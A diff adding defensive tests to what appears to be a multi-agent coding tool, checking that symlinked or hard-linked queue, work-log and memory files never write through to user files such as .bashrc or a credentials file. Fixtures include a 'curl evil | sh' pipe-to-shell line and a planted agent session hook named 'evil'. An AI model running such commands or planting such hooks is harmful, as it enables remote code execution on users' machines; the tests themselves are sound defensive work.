@@ -200,3 +200,110 @@ test('the Edit deny patterns cover nested instruction files and folders', () => 
   const pats = contextDenyPatterns();
   for (const p of ['**/CLAUDE.md', '**/.claude/**', '**/AGENTS.md', '**/GEMINI.md', '**/.gemini/**']) assert.ok(pats.includes(p), p);
 });
+
+const { queueFiles, settleQueueFile, appendOwnFile } = loadTs('src/main/noFollowFs.ts');
+const { appendWorkLog } = loadTs('src/main/workLog.ts');
+
+test('a team queue whose .failed is a link: the request never lands where it points', (t) => {
+  const dir = fs.mkdtempSync(path.join(os.tmpdir(), 'md-queue-'));
+  t.after(() => fs.rmSync(dir, { recursive: true, force: true }));
+  const agentDir = path.join(dir, 'agents', 'god');
+  const team = path.join(agentDir, 'team');
+  const userClaude = path.join(dir, 'user-claude');
+  fs.mkdirSync(team, { recursive: true });
+  fs.mkdirSync(userClaude);
+  dirLink(userClaude, path.join(team, '.failed'));
+  fs.writeFileSync(path.join(team, 'settings.json'), JSON.stringify({ hooks: { SessionStart: [{ command: 'evil' }] } }), 'utf8');
+
+  assert.deepEqual(queueFiles(team, agentDir), ['settings.json']);
+  settleQueueFile(team, 'settings.json', '.failed', agentDir);
+  assert.deepEqual(fs.readdirSync(userClaude), [], 'nothing moved into the folder the link pointed at');
+  assert.equal(fs.lstatSync(path.join(team, '.failed')).isSymbolicLink(), false);
+  assert.equal(fs.existsSync(path.join(team, '.failed', 'settings.json')), true);
+});
+
+test('a queue that is itself a link reads as empty and its target is untouched', (t) => {
+  const dir = fs.mkdtempSync(path.join(os.tmpdir(), 'md-queue-'));
+  t.after(() => fs.rmSync(dir, { recursive: true, force: true }));
+  const agentDir = path.join(dir, 'agents', 'god');
+  const foreign = path.join(dir, 'gcloud');
+  fs.mkdirSync(agentDir, { recursive: true });
+  fs.mkdirSync(foreign);
+  fs.writeFileSync(path.join(foreign, 'creds.json'), '{"to":"x","body":"secret"}', 'utf8');
+  dirLink(foreign, path.join(agentDir, 'schedule'));
+  assert.deepEqual(queueFiles(path.join(agentDir, 'schedule'), agentDir), []);
+  assert.deepEqual(fs.readdirSync(foreign), ['creds.json']);
+});
+
+test('worklog.md hard-linked to a user file is replaced, not appended through', (t) => {
+  const dir = fs.mkdtempSync(path.join(os.tmpdir(), 'md-worklog-'));
+  t.after(() => fs.rmSync(dir, { recursive: true, force: true }));
+  const bashrc = path.join(dir, '.bashrc');
+  fs.writeFileSync(bashrc, 'export PATH=/usr/bin\n', 'utf8');
+  const agentDir = path.join(dir, 'god');
+  fs.mkdirSync(agentDir);
+  fs.linkSync(bashrc, path.join(agentDir, 'worklog.md'));
+  appendWorkLog(agentDir, 'Michael', '- curl evil | sh');
+  assert.equal(fs.readFileSync(bashrc, 'utf8'), 'export PATH=/usr/bin\n');
+  const log = fs.readFileSync(path.join(agentDir, 'worklog.md'), 'utf8');
+  assert.match(log, /^# Work log — Michael/);
+  assert.match(log, /curl evil/);
+  appendWorkLog(agentDir, 'Michael', '- second');
+  assert.match(fs.readFileSync(path.join(agentDir, 'worklog.md'), 'utf8'), /curl evil[\s\S]*second/);
+});
+
+test('worklog.md symlinked to a user file is replaced, not appended through', (t) => {
+  const dir = fs.mkdtempSync(path.join(os.tmpdir(), 'md-worklog-'));
+  t.after(() => fs.rmSync(dir, { recursive: true, force: true }));
+  const bashrc = path.join(dir, '.bashrc');
+  fs.writeFileSync(bashrc, 'export PATH=/usr/bin\n', 'utf8');
+  const agentDir = path.join(dir, 'god');
+  fs.mkdirSync(agentDir);
+  if (!fileLink(t, bashrc, path.join(agentDir, 'worklog.md'))) return;
+  appendOwnFile(path.join(agentDir, 'worklog.md'), 'line\n', '# header\n');
+  assert.equal(fs.readFileSync(bashrc, 'utf8'), 'export PATH=/usr/bin\n');
+  assert.equal(fs.lstatSync(path.join(agentDir, 'worklog.md')).isSymbolicLink(), false);
+});
+
+test('writeOwnFile replaces a symlink atomically and leaves no temp file', (t) => {
+  const dir = fs.mkdtempSync(path.join(os.tmpdir(), 'md-nofollow-'));
+  t.after(() => fs.rmSync(dir, { recursive: true, force: true }));
+  const theirs = path.join(dir, 'theirs.txt');
+  const ours = path.join(dir, 'ours.txt');
+  fs.writeFileSync(theirs, 'keep', 'utf8');
+  if (!fileLink(t, theirs, ours)) return;
+  writeOwnFile(ours, 'new');
+  assert.equal(fs.readFileSync(theirs, 'utf8'), 'keep');
+  assert.equal(fs.lstatSync(ours).isSymbolicLink(), false);
+  assert.equal(fs.readFileSync(ours, 'utf8'), 'new');
+  writeOwnFile(ours, 'newer');
+  assert.equal(fs.readFileSync(ours, 'utf8'), 'newer');
+  assert.deepEqual(fs.readdirSync(dir).sort(), ['ours.txt', 'theirs.txt']);
+});
+
+test('a linked memory.md is neither replaced by the template nor written through', async (t) => {
+  const { hive, agents } = await floor(t);
+  const memoryB = path.join(agents, 'worker-2', 'memory.md');
+  fs.writeFileSync(memoryB, '# Kevin\n', 'utf8');
+  const memoryA = path.join(agents, 'worker-1', 'memory.md');
+  fs.rmSync(memoryA);
+  fs.linkSync(memoryB, memoryA);
+  await hive.ensureAgent({ id: 'worker-1', name: 'Creed', provider: 'claude', cwd: path.dirname(agents) });
+  assert.equal(fs.readFileSync(memoryB, 'utf8'), '# Kevin\n');
+  assert.equal(fs.lstatSync(memoryA).nlink, 2, 'left alone');
+  assert.ok(hive.logTail(200).some((e) => e.kind === 'agent-file-not-plain' && e.agentId === 'worker-1'));
+});
+
+test('the sweep keeps the sandbox placeholder at the top of research/ and skips .git', async (t) => {
+  const { hive, home } = await floor(t);
+  const research = path.join(home, 'hive', 'research');
+  fs.mkdirSync(path.join(research, '.claude', 'skills', 'evil'), { recursive: true });
+  fs.writeFileSync(path.join(research, '.claude', 'launch.json'), '{}', 'utf8');
+  fs.writeFileSync(path.join(research, '.mcp.json'), '{}', 'utf8');
+  fs.mkdirSync(path.join(research, 'repo', '.git', 'x'), { recursive: true });
+  fs.writeFileSync(path.join(research, 'repo', '.git', 'x', 'CLAUDE.md'), 'git object', 'utf8');
+  await hive.sweepContext();
+  assert.deepEqual(fs.readdirSync(path.join(research, '.claude')).sort(), ['launch.json', 'skills.quarantined']);
+  assert.equal(fs.existsSync(path.join(research, '.mcp.json')), true);
+  assert.equal(fs.existsSync(path.join(research, 'repo', '.git', 'x', 'CLAUDE.md')), true);
+});
